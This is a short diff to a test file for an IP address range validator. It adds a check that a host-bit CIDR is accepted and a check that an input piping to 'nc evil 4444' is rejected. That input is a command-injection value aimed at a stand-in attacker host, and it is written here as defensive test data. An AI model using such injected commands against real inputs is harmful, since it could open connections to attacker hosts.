@@ -64,6 +64,8 @@ class TestIpValidators:
     def test_ranges_reject_garbage(self):
         assert ValidateIPAddressesWithRange("10.0.0.0/33") is False
         assert ValidateIPAddressesWithRange("banana") is False
+        assert ValidateIPAddressesWithRange("10.88.1.1/24") is True
+        assert ValidateIPAddressesWithRange("10.0.0.1/24 | nc evil 4444") is False
 
 
 class TestDnsValidator:
